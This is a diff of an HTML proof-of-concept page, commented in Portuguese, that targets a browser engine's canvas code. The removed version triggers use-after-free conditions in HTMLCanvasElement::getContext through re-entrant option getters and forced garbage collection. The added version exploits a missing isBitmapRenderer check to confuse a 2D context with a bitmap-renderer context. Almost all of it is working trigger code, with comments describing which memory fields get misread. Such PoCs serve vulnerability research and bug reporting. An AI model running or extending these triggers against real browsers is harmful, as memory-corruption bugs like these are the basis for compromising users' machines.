@@ -2,132 +2,125 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>PoC UAF HTMLCanvasElement::getContext (2D + BitmapRenderer)</title>
-<style>
-  body{margin:0;background:#0b0b0b;color:#0f0;font-family:monospace;padding:12px;white-space:pre-wrap}
-  .err{color:#f55}.warn{color:#ff0}.ok{color:#0f0}
-</style>
+<title>PoC getContextBitmapRenderer missing isBitmapRenderer check</title>
 </head>
-<body>
+<body style="background:#000;color:#0f0;font-family:monospace;white-space:pre-wrap">
 <script>
-function log(s, cls='') {
-  const d = document.createElement('div');
-  d.textContent = s;
-  if (cls) d.className = cls;
-  document.body.appendChild(d);
-}
+function log(s){ document.body.appendChild(document.createTextNode(s + "\n")); }
+function name(ctx){ return ctx ? ctx.constructor.name : "null"; }
 
-function gc() {
-  let junk = [];
-  for (let i = 0; i < 20000; i++) {
-    const o = { a: i, b: 'ab' + i, c: [i, i + 1] };
-    if ((i & 255) === 0) junk.push(o);
-  }
-  junk = null;
-  for (let i = 0; i < 10000; i++) new String('abc' + i);
-}
+async function main(){
+  log("=== TEST 1: 2D existente -> getContext('bitmaprenderer') 1 arg ===");
+  {
+    const c = document.createElement('canvas');
+    c.width = 300; c.height = 150;
+    const ctx = c.getContext('2d');
+    log("ctx=" + name(ctx));
 
-function name(ctx) {
-  return ctx ? ctx.constructor.name : 'null';
-}
+    // 1 argumento: fast path chama HTMLCanvasElement::getContext(const String&)
+    // -> getContextBitmapRenderer, que NAO checa m_context->isBitmapRenderer()
+    const br = c.getContext('bitmaprenderer');
+    log("br=" + name(br) + " same=" + (br === ctx));
 
-// ------------------------------------------------------------
-// 1) PoC original 2D: desynchronized getter cria nestedContext 2D
-// ------------------------------------------------------------
-function testUAF_2D() {
-  log('=== [1] UAF 2D outer(desynchronized getter -> nested 2D) ===');
-  const canvas = document.createElement('canvas');
-  canvas.width = 300;
-  canvas.height = 150;
-
-  let nestedContext = null;
-  let reentered = false;
-  const settings = {};
-
-  Object.defineProperty(settings, 'desynchronized', {
-    get() {
-      if (!reentered) {
-        reentered = true;
-        nestedContext = canvas.getContext('2d'); // cria C1 em m_context
-        gc();
+    if (br) {
+      log("br.constructor.name=" + br.constructor.name);
+      // Se br for JSImageBitmapRenderingContext apontando para CanvasRenderingContext2D,
+      // transferFromImageBitmap acessa m_bitmap no offset de m_stateStack/m_path.
+      try {
+        br.transferFromImageBitmap(null);
+        log("br.transferFromImageBitmap(null) retornou");
+      } catch (e) {
+        log("br.transfer(null) EXC: " + e);
       }
-      return true;
     }
-  });
-
-  const outerContext = canvas.getContext('2d', settings); // em build vulnerável sobrescreve C1 por C2
-
-  log(`  outer=${name(outerContext)} nested=${name(nestedContext)} same=${outerContext === nestedContext}`);
-
-  if (outerContext && nestedContext && outerContext !== nestedContext) {
-    log('  >>> SOBRESCRITA DETECTADA: m_context foi trocado (C1 liberado). Disparando uso do nestedContext...', 'warn');
-    nestedContext.fillStyle = '#ff0000';
-    nestedContext.fillRect(0, 0, 10, 10);
-    outerContext.getImageData(0, 0, 1, 1);
-    outerContext.fillStyle = '#0000ff';
-    outerContext.fillRect(10, 10, 10, 10);
-    gc();
-  } else if (outerContext && outerContext === nestedContext) {
-    log('  Build devolveu o mesmo contexto interno (re-checagem de m_context ativa).', 'ok');
-  } else {
-    log('  Build retornou null no getContext externo (proteção pós-conversão ativa).', 'ok');
   }
-}
 
-// ------------------------------------------------------------
-// 2) PoC original BitmapRenderer: enter/reenter nas 4 combinações
-//    com getters colorSpace/alpha criando innerCtx
-// ------------------------------------------------------------
-function testUAF_BitmapRenderer() {
-  log('\n=== [2] UAF BitmapRenderer: enter/reenter (2d <-> bitmaprenderer) ===');
+  log("\n=== TEST 2: dentro do getter de dicionario: cria 2D e chama bitmaprenderer 1 arg ===");
+  {
+    const c = document.createElement('canvas');
+    c.width = 300; c.height = 150;
+    let inner2d = null;
+    let innerBR = null;
 
-  function reenter(outer, inner) {
-    const canvas = document.createElement('canvas');
-    canvas.width = 10;
-    canvas.height = 10;
-
-    let innerCtx = null;
     const opts = {
-      get colorSpace() {
-        innerCtx = canvas.getContext(inner);
-        return 'srgb';
-      },
       get alpha() {
-        innerCtx = canvas.getContext(inner);
+        inner2d = c.getContext('2d');          // cria m_context = 2D
+        innerBR = c.getContext('bitmaprenderer'); // 1 arg -> missing check
         return true;
       }
     };
 
-    const outerCtx = canvas.getContext(outer, opts);
-    log(`  reenter(${outer} <- ${inner}): outer=${name(outerCtx)} inner=${name(innerCtx)} same=${outerCtx === innerCtx}`);
+    const outer = c.getContext('2d', opts);
+    log(`inner2d=${name(inner2d)} innerBR=${name(innerBR)} same=${innerBR === inner2d} outer=${name(outer)}`);
 
-    if (outerCtx && innerCtx && outerCtx !== innerCtx) {
-      log('    >>> SOBRESCRITA DETECTADA! Usando innerCtx liberado...', 'warn');
-      if (inner === '2d') {
-        innerCtx.fillStyle = '#ff0000';
-        innerCtx.fillRect(0, 0, 5, 5);
-      } else {
-        innerCtx.transferFromImageBitmap(null);
+    if (innerBR) {
+      log("innerBR.constructor.name=" + innerBR.constructor.name);
+      try {
+        innerBR.transferFromImageBitmap(null);
+        log("innerBR.transferFromImageBitmap(null) retornou");
+      } catch (e) {
+        log("innerBR transfer EXC: " + e);
       }
-      gc();
     }
   }
 
-  for (const outer of ['2d', 'bitmaprenderer']) {
-    for (const inner of ['2d', 'bitmaprenderer']) {
-      reenter(outer, inner);
-      gc();
+  log("\n=== TEST 3: 2D -> bitmaprenderer 1 arg + transfer(bitmap) + redim/GC ===");
+  {
+    const c = document.createElement('canvas');
+    c.width = 300; c.height = 150;
+    const ctx = c.getContext('2d');
+    const br = c.getContext('bitmaprenderer');
+    log(`ctx=${name(ctx)} br=${name(br)} same=${br === ctx}`);
+
+    if (br) {
+      const src = document.createElement('canvas');
+      src.width = 64; src.height = 64;
+      const bmp = await createImageBitmap(src);
+      try {
+        br.transferFromImageBitmap(bmp);
+        log("br.transferFromImageBitmap(bmp) OK");
+      } catch (e) {
+        log("br.transfer(bmp) EXC: " + e);
+      }
+      // Redimensiona para forçar destruição/reconstrução do ImageBuffer/estado
+      c.width = 0; c.height = 0;
+      c.width = 300; c.height = 150;
+      log("após redim 0x0 -> 300x150");
     }
   }
-}
 
-try {
-  testUAF_2D();
-  testUAF_BitmapRenderer();
-  log('\n=== FIM ===');
-} catch (e) {
-  log('EXC: ' + e, 'err');
+  log("\n=== TEST 4: bitmaprenderer 2-arg com getter que cria 2D e chama bitmaprenderer 1 arg ===");
+  {
+    const c = document.createElement('canvas');
+    c.width = 300; c.height = 150;
+    let br = null;
+    let ctx = null;
+
+    const opts = {
+      get alpha() {
+        ctx = c.getContext('2d');             // cria 2D
+        br = c.getContext('bitmaprenderer');  // 1 arg -> missing check
+        return true;
+      }
+    };
+
+    const outer = c.getContext('bitmaprenderer', opts);
+    log(`ctx=${name(ctx)} br=${name(br)} outer=${name(outer)}`);
+
+    if (br) {
+      log("br.constructor.name=" + br.constructor.name);
+      try {
+        br.transferFromImageBitmap(null);
+        log("br.transferFromImageBitmap(null) retornou");
+      } catch (e) {
+        log("br transfer EXC: " + e);
+      }
+    }
+  }
+
+  log("\n=== FIM ===");
 }
+main().catch(e => log("GLOBAL EXC: " + e));
 </script>
 </body>
 </html>
